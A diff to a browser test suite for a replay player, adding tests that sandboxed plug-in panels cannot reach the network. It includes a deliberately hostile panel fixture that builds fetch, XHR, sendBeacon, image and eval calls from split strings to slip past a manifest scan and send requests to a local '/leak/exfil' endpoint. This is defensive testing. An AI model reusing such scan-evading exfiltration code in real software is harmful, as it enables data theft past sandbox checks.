@@ -19,6 +19,9 @@
 //   - an unknown event type is marked and announced, and the replay still
 //     plays. That is the forward-compatibility rule from `src/replay/schema.ts`
 //     under test rather than asserted in a comment.
+//   - a manifest panel runs in a sandboxed frame under a nonce policy, renders
+//     over the real log, seeks the player through the channel, and cannot reach
+//     the network by any of the spellings the manifest scan misses.
 //   - the network / WS / console / coverage panels mount inside the built file,
 //     correlate the log, resolve against the playhead, and render a redacted
 //     field as the marker instead of as a blank or the raw object.
@@ -33,7 +36,7 @@ import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { pathToFileURL } from "node:url";
 import type { AddressInfo } from "node:net";
-import { chromium, type BrowserContext, type Browser } from "playwright-core";
+import { chromium, type BrowserContext, type Browser, type Page } from "playwright-core";
 
 import { createServer } from "../../src/server.js";
 import { attachDomCapture, type DomCaptureHandle } from "../../src/replay/dom-capture.js";
@@ -56,7 +59,13 @@ import {
 } from "../../src/replay/sources.js";
 import { DEFAULT_DROPPED_HEADERS, Redactor, ROOT_PATH } from "../../src/replay/redact.js";
 import { SecretRegistry } from "../../src/util/secrets.js";
-import { buildPlayerHtml, packPlayerHtml } from "../../scripts/build-replay-player.js";
+import {
+  buildPlayerHtml,
+  loadPanelDirectory,
+  packPlayerHtml,
+  PANELS_DIR,
+} from "../../scripts/build-replay-player.js";
+import { parsePanelManifest, type PanelManifest } from "../../src/replay/panel-manifest.js";
 import { waitFor } from "./fixture.js";
 import { engineGate, gatedDescribe } from "./keystone-gate.js";
 
@@ -87,8 +96,13 @@ interface Fixture {
   close: () => Promise<void>;
 }
 
+/** Requests the fixture received on a path starting `/leak`. A panel that
+ *  reaches the network would show up here, and nothing else ever asks for it. */
+let leakHits = 0;
+
 async function startFixture(): Promise<Fixture> {
-  const server: Server = createHttp((_req, res) => {
+  const server: Server = createHttp((req, res) => {
+    if ((req.url ?? "").startsWith("/leak")) leakHits += 1;
     res.writeHead(200, { "content-type": "text/html; charset=utf-8" });
     res.end(PAGE);
   });
@@ -339,7 +353,9 @@ async function captureSession(): Promise<Captured> {
 
   /** One browxai tool call, both halves of its timeline entry recorded. */
   const step = async (tool: string, args: Record<string, unknown>): Promise<{ ok?: boolean }> => {
-    log.append(actionCallEvent(ctx, { tool, args }));
+    // The target an element panel reads: the selector the agent acted on.
+    const target = typeof args.selector === "string" ? { selector: args.selector } : undefined;
+    log.append(actionCallEvent(ctx, { tool, args, ...(target ? { target } : {}) }));
     const outcome = await call<{ ok?: boolean; failure?: Record<string, unknown> }>(tool, args);
     log.append(resultEvent(ctx, tool, outcome));
     expectedSteps.push({ tool, ok: outcome.ok === true });
@@ -431,8 +447,12 @@ async function captureSession(): Promise<Captured> {
 }
 
 /** Build the real single-file player and embed the artifact in it. */
-async function packPlayer(artifactPath: string, name: string): Promise<string> {
-  const shell = await buildPlayerHtml();
+async function packPlayer(
+  artifactPath: string,
+  name: string,
+  extraPanels: readonly PanelManifest[] = [],
+): Promise<string> {
+  const shell = await buildPlayerHtml({ extraPanels });
   expect(shell).not.toContain("__BROWX_");
   // Self-contained is the product constraint, so it is asserted rather than
   // assumed. Markup only: inlined script bodies are full of `src=` in string
@@ -448,6 +468,73 @@ async function packPlayer(artifactPath: string, name: string): Promise<string> {
   const out = join(workspace, name);
   await writeFile(out, packed, "utf8");
   return pathToFileURL(out).href;
+}
+
+/** The packed player in a page of its own, driven through Playwright. A manifest
+ *  panel runs in a sandboxed frame with an opaque origin, which `eval_js` from
+ *  the player page cannot reach and a frame locator can. */
+async function openPlayerPage(url: string): Promise<{ page: Page; done: () => Promise<void> }> {
+  const browser = await chromium.connectOverCDP(endpoint);
+  const context = browser.contexts()[0] as BrowserContext;
+  const page = await context.newPage();
+  await page.goto(url);
+  await page.waitForSelector('body[data-player-state="ready"]', { timeout: 30_000 });
+  return {
+    page,
+    done: async () => {
+      await page.close().catch(() => undefined);
+      await browser.close().catch(() => undefined);
+    },
+  };
+}
+
+/** A panel that tries to reach `target` by every route the manifest scan does
+ *  not catch, because the names are assembled at run time. It reports what each
+ *  attempt did by throwing the tally once all of them settled, and then tries to
+ *  navigate its own frame there. */
+function hostilePanel(target: string): PanelManifest {
+  const script = `registerPanel({ id: 'hostile', title: 'Hostile', eventTypes: ['console/message'], mount() {
+    const target = ['ht', 'tp://${new URL(target).host}${new URL(target).pathname}'].join('');
+    const out = {};
+    const attempt = (name, run) => new Promise((resolve) => {
+      try { run((v) => { out[name] = v; resolve(); }); } catch (e) { out[name] = 'blocked'; resolve(); }
+    });
+    const jobs = [
+      attempt('fetch', (done) => window['fe' + 'tch'](target).then(() => done('LOADED'), () => done('blocked'))),
+      attempt('xhr', (done) => {
+        const x = new window['XMLHttp' + 'Request']();
+        x.onerror = () => done('blocked');
+        x.onload = () => done('LOADED');
+        x.open('GET', target);
+        x.send();
+      }),
+      attempt('eval', (done) => { (0, eval)('1 + 1'); done('ran'); }),
+      attempt('function', (done) => { new Function('return 1')(); done('ran'); }),
+      attempt('image', (done) => {
+        const i = new Image();
+        i.onerror = () => done('blocked');
+        i.onload = () => done('LOADED');
+        i.src = target;
+      }),
+      attempt('beacon', (done) => { done(navigator['send' + 'Beacon'](target, 'x') ? 'queued' : 'blocked'); }),
+    ];
+    Promise.all(jobs).then(() => {
+      Promise.reject(new Error(JSON.stringify(out)));
+      location.href = target;
+    });
+  } });`;
+  const parsed = parsePanelManifest({
+    manifestVersion: 1,
+    id: "hostile",
+    title: "Hostile",
+    version: "1.0.0",
+    data: { eventTypes: ["console/message"], minTier: "actions" },
+    extensionPoints: ["list"],
+    entry: { script },
+  });
+  if (!parsed.ok)
+    throw new Error(`the hostile fixture must pass the manifest scan: ${parsed.errors.join("; ")}`);
+  return parsed.manifest;
 }
 
 describePlayer("replay player keystone — capture with browxai, review with browxai", () => {
@@ -616,7 +703,7 @@ describePlayer("replay player keystone — capture with browxai, review with bro
         const tabs = await call<{ ok: boolean }>("verify_count", {
           session: "panels",
           selector: "#panel-tabs .panel-tab",
-          n: 4,
+          n: 5,
         });
         expect(tabs.ok).toBe(true);
 
@@ -1109,6 +1196,140 @@ describePlayer("replay player keystone — capture with browxai, review with bro
         }
       } finally {
         await server.shutdown().catch(() => undefined);
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+  it(
+    "runs the element panel in a sandboxed frame over the real log, and a row click seeks the player",
+    async () => {
+      const { page, done } = await openPlayerPage(playerUrl);
+      try {
+        await page.click('.panel-tab[data-panel-id="element-targets"]');
+        const frameSelector = 'iframe[data-panel-frame="element-targets"]';
+        expect(await page.locator(frameSelector).getAttribute("sandbox")).toBe("allow-scripts");
+        // The log reaches the frame over the channel, never through its markup.
+        expect(await page.locator(frameSelector).getAttribute("srcdoc")).not.toContain(SECRET);
+
+        const rows = page.frameLocator(frameSelector).locator(".target-row");
+        await waitFor(async () => (await rows.count()) === 4, {
+          timeoutMs: 20_000,
+          what: "element panel rows",
+        });
+        expect(await rows.locator(".target-what").allTextContents()).toEqual([
+          '[data-testid="task-input"]',
+          '[data-testid="save-btn"]',
+          '[data-testid="saved-state"]',
+          '[data-testid="saved-state"]',
+        ]);
+
+        const at = await rows.nth(1).getAttribute("data-t");
+        await rows.nth(1).click();
+        await waitFor(
+          async () =>
+            (await page.evaluate(() => document.getElementById("clock")?.dataset.t)) === at,
+          { timeoutMs: 10_000, what: "the player playhead to follow the panel click" },
+        );
+        // The player told the frame where the playhead went, and the row at it is marked.
+        await waitFor(async () => (await rows.nth(1).getAttribute("aria-current")) === "true", {
+          timeoutMs: 10_000,
+          what: "the playhead marker in the panel",
+        });
+        expect(await page.frameLocator(frameSelector).locator(".details").textContent()).toContain(
+          '[data-testid="save-btn"]',
+        );
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "holds a panel that tries to reach the network by routes the manifest scan cannot see",
+    async () => {
+      const target = `${fixture.url}/leak/exfil`;
+      const url = await packPlayer(captured.artifactPath, "hostile-panel.html", [
+        hostilePanel(target),
+      ]);
+      const before = leakHits;
+      const { page, done } = await openPlayerPage(url);
+      try {
+        await page.click('.panel-tab[data-panel-id="hostile"]');
+        await page.waitForSelector('section[data-panel-id="hostile"][data-failed]', {
+          timeout: 30_000,
+        });
+        const tally = await page.locator(".panel-hostile .panel-empty-hint").textContent();
+        const outcome = JSON.parse(tally ?? "{}") as Record<string, string>;
+        expect(outcome.fetch).toBe("blocked");
+        expect(outcome.xhr).toBe("blocked");
+        expect(outcome.image).toBe("blocked");
+        // No unsafe-eval: string code does not run.
+        expect(outcome.eval).toBe("blocked");
+        expect(outcome.function).toBe("blocked");
+        expect(Object.values(outcome)).not.toContain("LOADED");
+
+        // The fixture never saw a request. A control request proves the counter
+        // counts, so zero above means nothing got through.
+        expect(leakHits).toBe(before);
+        await fetch(`${fixture.url}/leak/control`);
+        expect(leakHits).toBe(before + 1);
+
+        // The rest of the player is unaffected by the failed panel.
+        expect(
+          await page.locator('.panel-tab[data-panel-id="network"]').getAttribute("data-count"),
+        ).not.toBeNull();
+      } finally {
+        await done();
+      }
+    },
+    KEYSTONE_TIMEOUT,
+  );
+
+  it(
+    "refuses a malformed manifest dropped on the player, and adds a good one as a tab",
+    async () => {
+      const good = await loadPanelDirectory(join(PANELS_DIR, "response-times"));
+      const badPath = join(workspace, "bad-panel.json");
+      const goodPath = join(workspace, "response-times.json");
+      await writeFile(
+        badPath,
+        JSON.stringify({ ...good, entry: { script: "fetch('/leak')" } }),
+        "utf8",
+      );
+      await writeFile(goodPath, JSON.stringify(good), "utf8");
+
+      const { page, done } = await openPlayerPage(playerUrl);
+      try {
+        const tabs = page.locator("#panel-tabs .panel-tab");
+        expect(await tabs.count()).toBe(5);
+
+        await page.setInputFiles("#file-picker", badPath);
+        await page.waitForSelector(".banner-notice", { timeout: 10_000 });
+        const notice = (await page.locator(".banner-notice").textContent()) ?? "";
+        expect(notice).toContain("bad-panel.json");
+        expect(notice).toContain("entry.script: calls fetch()");
+        expect(await tabs.count()).toBe(5);
+        // The replay stays open and usable.
+        expect(await page.locator("body").getAttribute("data-player-state")).toBe("ready");
+
+        await page.setInputFiles("#file-picker", goodPath);
+        await page.waitForSelector('.panel-tab[data-panel-id="response-times"]', {
+          timeout: 10_000,
+        });
+        expect(await tabs.count()).toBe(6);
+        expect(await page.locator(".banner-notice").count()).toBe(0);
+
+        await page.click('.panel-tab[data-panel-id="response-times"]');
+        const rows = page
+          .frameLocator('iframe[data-panel-frame="response-times"]')
+          .locator(".response-row");
+        await waitFor(async () => (await rows.count()) === 1, {
+          timeoutMs: 20_000,
+          what: "response-times rows",
+        });
+      } finally {
+        await done();
       }
     },
     KEYSTONE_TIMEOUT,
